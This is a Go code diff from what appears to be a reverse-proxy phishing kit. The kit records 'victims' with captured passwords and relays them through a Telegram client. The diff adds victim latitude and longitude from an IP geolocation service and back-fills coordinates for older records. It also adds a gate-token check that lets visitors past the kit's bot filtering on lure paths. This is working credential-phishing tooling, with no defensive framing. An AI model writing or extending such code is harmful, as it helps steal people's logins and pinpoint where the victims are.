@@ -60,6 +60,8 @@ type Victim struct {
 	CountryCode string             `json:"country_code"`
 	City        string             `json:"city"`
 	ISP         string             `json:"isp"`
+	Lat         float64            `json:"lat,omitempty"`
+	Lon         float64            `json:"lon,omitempty"`
 	UserAgent   string             `json:"user_agent"`
 	FirstSeen   time.Time          `json:"first_seen"`
 	LastSeen    time.Time          `json:"last_seen"`
@@ -115,6 +117,8 @@ type geoResp struct {
 	CountryCode string `json:"countryCode"`
 	City        string `json:"city"`
 	ISP         string `json:"isp"`
+	Lat         float64 `json:"lat"`
+	Lon         float64 `json:"lon"`
 }
 
 // geoInfo is what the sessions table shows about where a visitor sat.
@@ -123,6 +127,8 @@ type geoInfo struct {
 	CountryCode string
 	City        string
 	ISP         string
+	Lat         float64
+	Lon         float64
 }
 
 func fetchGeo(ip string) geoInfo {
@@ -133,7 +139,7 @@ func fetchGeo(ip string) geoInfo {
 		return geoInfo{Country: "Local", CountryCode: "LO", City: "Test Network", ISP: "Local network"}
 	}
 	client := &http.Client{Timeout: 6 * time.Second}
-	resp, err := client.Get("http://ip-api.com/json/" + ip + "?fields=status,country,countryCode,city,isp")
+	resp, err := client.Get("http://ip-api.com/json/" + ip + "?fields=status,country,countryCode,city,isp,lat,lon")
 	if err != nil {
 		return geoInfo{}
 	}
@@ -142,7 +148,7 @@ func fetchGeo(ip string) geoInfo {
 	if json.NewDecoder(resp.Body).Decode(&g) != nil || g.Status != "success" {
 		return geoInfo{}
 	}
-	return geoInfo{Country: g.Country, CountryCode: g.CountryCode, City: g.City, ISP: g.ISP}
+	return geoInfo{Country: g.Country, CountryCode: g.CountryCode, City: g.City, ISP: g.ISP, Lat: g.Lat, Lon: g.Lon}
 }
 
 func (ds *DataStore) lookupGeo(vid, ip string) {
@@ -151,6 +157,7 @@ func (ds *DataStore) lookupGeo(vid, ip string) {
 	defer ds.mu.Unlock()
 	if v, ok := ds.victims[vid]; ok {
 		v.Country, v.CountryCode, v.City, v.ISP = g.Country, g.CountryCode, g.City, g.ISP
+		v.Lat, v.Lon = g.Lat, g.Lon
 		v.geoDone = true
 		ds.persist()
 	}
@@ -213,7 +220,7 @@ func NewDataStore(dir string, tg *TelegramClient) *DataStore {
 		ds.mu.Lock()
 		var stale []struct{ id, ip string }
 		for id, v := range ds.victims {
-			if v != nil && (v.Country == "Local" || v.Country == "") && v.IP != "" {
+			if v != nil && (v.Country == "Local" || v.Country == "" || (v.Lat == 0 && v.Lon == 0)) && v.IP != "" {
 				stale = append(stale, struct{ id, ip string }{id, v.IP})
 			}
 		}
@@ -344,6 +351,7 @@ func (ds *DataStore) mergeDuplicatesLocked() {
 			keep.Password = v.Password
 			if v.Country != "" {
 				keep.Country, keep.CountryCode, keep.City, keep.ISP = v.Country, v.CountryCode, v.City, v.ISP
+				keep.Lat, keep.Lon = v.Lat, v.Lon
 			}
 			if len(v.Custom) > 0 {
 				keep.Custom = v.Custom
@@ -1617,6 +1625,10 @@ func (e *Engine) authorized(r *http.Request) (bool, bool) {
 	if !e.lureGateEnabled() {
 		return true, false
 	}
+	// A request that just came through the gate token was already verified.
+	if gateOK(r) {
+		return true, true
+	}
 	// Lure paths are checked before the clearance cookie. A returning victim
 	// still carries the cookie, and the lure path only exists on the phish
 	// host, so it has to be rewritten to the landing root every time or the
@@ -1926,6 +1938,12 @@ func (e *Engine) ServeHTTP(w http.ResponseWriter, r *http.Request) {
 		log.Printf("[tap] %s %s%s len=%d ct=%s", r.Method, r.Host, r.URL.Path, r.ContentLength, r.Header.Get("Content-Type"))
 	}
 	if e.handleBotGuard(w, r) {
+		return
+	}
+	// A visitor arriving from the external gate carries a one-time token. It
+	// is checked before botguard so a verified human is rescued from any
+	// earlier block, whatever ISP their network resolves to.
+	if e.handleGateToken(w, r) {
 		return
 	}
 	if r.Method == http.MethodPost {
